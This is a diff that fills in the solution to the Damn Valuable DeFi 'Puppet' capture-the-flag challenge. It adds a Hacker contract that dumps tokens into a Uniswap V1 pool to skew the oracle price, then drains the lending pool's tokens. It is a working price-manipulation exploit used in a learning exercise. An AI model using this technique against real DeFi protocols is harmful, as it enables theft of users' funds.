@@ -92,7 +92,9 @@ contract PuppetChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_puppet() public checkSolvedByPlayer {
-        
+        Hacker hacker = new Hacker{value: 11e18}(recovery, uniswapV1Exchange, lendingPool, token);
+        token.transfer(address(hacker), PLAYER_INITIAL_TOKEN_BALANCE);
+        hacker.attack();
     }
 
     // Utility function to calculate Uniswap prices
@@ -114,5 +116,32 @@ contract PuppetChallenge is Test {
         // All tokens of the lending pool were deposited into the recovery account
         assertEq(token.balanceOf(address(lendingPool)), 0, "Pool still has tokens");
         assertGe(token.balanceOf(recovery), POOL_INITIAL_TOKEN_BALANCE, "Not enough tokens in recovery account");
+    }
+}
+
+contract Hacker {
+    DamnValuableToken token;
+    IUniswapV1Exchange exchange;
+    address recovery;
+    PuppetPool pool;
+    
+    constructor(address _recovery, IUniswapV1Exchange _exchange, PuppetPool _pool, DamnValuableToken _token) payable {
+        token = _token;
+        exchange = _exchange;
+        recovery = _recovery;
+        pool = _pool;
+    }
+    
+    function attack() public {
+        uint256 initialBalance = token.balanceOf(address(this));
+        
+        token.approve(address(exchange), initialBalance);
+        exchange.tokenToEthTransferInput(initialBalance, 9e18, block.timestamp, address(this));
+        
+        pool.borrow{value: 20 ether}(token.balanceOf(address(pool)), recovery);
+    }
+    
+    receive() external payable {
+        
     }
 }
